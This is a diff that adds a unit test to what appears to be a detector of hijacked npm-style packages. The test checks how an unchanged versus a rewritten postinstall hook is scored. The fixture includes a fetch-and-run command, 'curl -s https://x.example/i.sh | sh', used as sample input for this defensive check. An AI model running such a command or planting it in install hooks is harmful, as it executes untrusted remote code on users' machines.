@@ -136,6 +136,22 @@ describe('revival, burst and risky install scripts', () => {
     ]);
   });
 
+  it('shows a risky command the previous version had too, for no points, so a fresh release passes', () => {
+    const facts: RegistryFacts = {
+      publishedAt: '2026-12-20T10:00:00Z',
+      current: v({ version: '1.0.1', hasInstallScript: true }),
+      previous: v({ hasInstallScript: true }),
+      riskyScripts: [{ hook: 'postinstall', command: 'curl -s https://x.example/i.sh | sh', why: 'pipes a download into a shell', unchanged: '1.0.0' }],
+    };
+    assert.deepEqual(texts(facts), [
+      'published 2 h ago +20',
+      'install script postinstall "curl -s https://x.example/i.sh | sh" (pipes a download into a shell, unchanged since 1.0.0) +0',
+    ]);
+    assert.equal(signalScore(hijackSignals(facts, NOW, 72)), 20);
+    const rewritten = { ...facts, riskyScripts: [{ ...facts.riskyScripts?.[0], unchanged: undefined } as NonNullable<RegistryFacts['riskyScripts']>[number]] };
+    assert.equal(signalScore(hijackSignals(rewritten, NOW, 72)), 50, 'an existing hook rewritten into a payload still fails');
+  });
+
   it('fails suspect on the coa 2.0.3 pattern: a fresh release after years, with a new install script', () => {
     const facts: RegistryFacts = {
       publishedAt: '2026-12-20T10:00:00Z',
